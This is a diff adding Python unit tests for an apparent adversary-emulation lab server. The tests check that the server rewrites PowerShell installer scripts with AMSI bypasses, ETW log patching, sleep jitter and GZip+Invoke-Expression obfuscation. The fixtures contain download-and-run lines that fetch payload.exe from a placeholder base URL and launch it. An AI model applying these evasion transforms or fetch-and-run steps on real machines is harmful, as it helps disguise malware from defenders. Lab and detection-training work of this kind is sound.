@@ -259,6 +259,131 @@ class FacilitatorTests(unittest.TestCase):
                     httpd.shutdown()
                     httpd.server_close()
 
+    def test_evasion_standard_transforms(self):
+        """POST /api/evasion level=standard adds AMSI bypass and replaces WebClient."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Url = "$Base/rmm/alpha/payload.exe"\n'
+                '$File  = "$env:PUBLIC\\payload.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process $File\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion', 'off'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'level': 'standard'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertEqual(data['level'], 'standard')
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertIn('msiInit', result)
+                    self.assertIn('Net.WebClient', result)
+                    self.assertNotIn('Invoke-WebRequest', result)
+                    self.assertIn('WindowsServices', result)
+                    self.assertNotIn('$env:PUBLIC', result)
+                    # Revert
+                    body = json.dumps({'level': 'off'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion = 'off'
+
+    def test_evasion_full_adds_jitter_and_etw(self):
+        """POST /api/evasion level=full adds jitter and ETW patch."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = '$Tool = "alpha"\nBeacon "test"\n'
+            (script_dir / 'install.ps1').write_text(original)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion', 'off'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'level': 'full'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertIn('Start-Sleep', result)
+                    self.assertIn('PSEtwLogProvider', result)
+                    self.assertIn('msiInit', result)
+                    # Body content still present
+                    self.assertIn('$Tool = "alpha"', result)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion = 'off'
+
+    def test_evasion_plus_difficulty_compose(self):
+        """Evasion header stays outside obfuscated blob in extra-hard mode."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '# Comment\n'
+                '$Url = "$Base/rmm/alpha/p.exe"\n'
+                '$File  = "$env:PUBLIC\\p.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion', 'off'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Set evasion first, then difficulty
+                    for route, payload in [
+                        ('/api/evasion', {'level': 'standard'}),
+                        ('/api/difficulty', {'mode': 'extra-hard'}),
+                    ]:
+                        body = json.dumps(payload).encode()
+                        req = Request(base + route, data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            json.load(response)
+                    result = (script_dir / 'install.ps1').read_text()
+                    # AMSI bypass is in plaintext header (not inside the blob)
+                    self.assertIn('msiInit', result)
+                    # The blob uses GZip+IEX
+                    self.assertIn('GZipStream', result)
+                    self.assertIn('Invoke-Expression', result)
+                    # Original source text is NOT visible (it's obfuscated)
+                    self.assertNotIn('# Comment', result)
+                    self.assertNotIn('Invoke-WebRequest', result)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion = 'off'
+                    server._difficulty = 'normal'
+
     def test_cors_preflight(self):
         """OPTIONS requests return CORS headers for the in-page console."""
         with tempfile.TemporaryDirectory() as temporary:
